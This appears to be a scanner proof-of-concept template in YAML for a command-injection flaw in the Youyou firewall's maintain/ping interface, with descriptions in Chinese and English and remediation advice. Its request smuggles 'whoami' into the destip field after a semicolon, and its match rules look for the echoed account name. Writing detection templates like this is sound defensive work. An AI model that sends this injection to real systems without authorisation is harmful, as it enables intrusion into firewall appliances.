@@ -1,0 +1,74 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0113
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /index.php?c=maintain&a=ping
+    Headers: 'Cookie: your-cookie'
+    PostData: interface=&destip=127.0.0.1;whoami
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      nt authority
+      desktop-
+      administrator
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: CWE-78
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - php
+Tags:
+  - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 佑友防火墙后台接口maintain存在命令执行漏洞
+    Description: |-
+      佑友防火墙网关管理系统maintain存在命令执行漏洞，攻击者可利用该漏洞将恶意的系统命令拼接到正常命令中，从而造成命令执行攻击。
+      响应体出现 `whoami` 输出（Windows 账户名）——命令执行结果回显，是硬证据。
+      回显特征较短，若页面本身含相同字样可能误报（请人工复核命中证据）；无回显的目标应改用反连（oob）类模版。
+      扫描时发送上述探测请求，当响应中出现所述特征时即判定存在该漏洞；未出现则视为不存在或已修复。
+    Solution: 禁止把用户输入拼接进命令执行函数（`system/exec/ProcessBuilder`）；使用参数数组形式调用、对输入做白名单校验；Web 进程降权运行。
+    AffectedProducts: 指纹：app="佑友-佑友防火墙"
+  en:
+    Name: Youyou Firewall Backend maintain Interface Command Execution Vulnerability
+    Description: |-
+      The Youyou Firewall Gateway Management System maintain interface has a command execution vulnerability; an attacker can exploit it to concatenate malicious system commands into legitimate commands, resulting in a command execution attack.
+      The response body contains `whoami` output (a Windows account name) — an echoed command execution result, which is hard evidence.
+      The echo signature is short; false positives are possible if the page itself contains the same text (please review the matched evidence manually); targets without echo should switch to reverse-connection (OOB) style templates.
+    Solution: Do not concatenate user input into command execution functions (`system/exec/ProcessBuilder`); call them with an argument-array form and validate input against a whitelist; run the web process with reduced privileges.
+    AffectedProducts: 'Fingerprint: app="佑友-佑友防火墙"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
